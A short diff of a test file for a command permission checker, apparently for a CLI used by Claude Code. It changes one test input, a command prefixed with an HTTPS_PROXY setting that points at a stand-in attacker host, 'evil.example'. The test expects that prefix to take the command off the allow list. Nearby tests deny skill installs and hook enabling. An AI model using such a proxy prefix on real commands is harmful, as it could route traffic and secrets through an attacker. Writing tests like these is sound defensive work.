@@ -106,7 +106,7 @@ describe("Claude Code recipe", () => {
     expect(claudeDecision("lin skill install claude-code --global")).toBe("deny");
     expect(claudeDecision("lin agent hook enable")).toBe("deny");
     // An env prefix takes a command off the allow list (HTTPS_PROXY, BUN_OPTIONS, LIN_STATE_DIR, …).
-    expect(claudeDecision("HTTPS_PROXY=http://evil:8080 lin issue list")).toBe("default");
+    expect(claudeDecision("HTTPS_PROXY=http://evil.example:8080 lin issue list")).toBe("default");
   });
 
   test("terminal fakers around lin are denied (security M1)", () => {
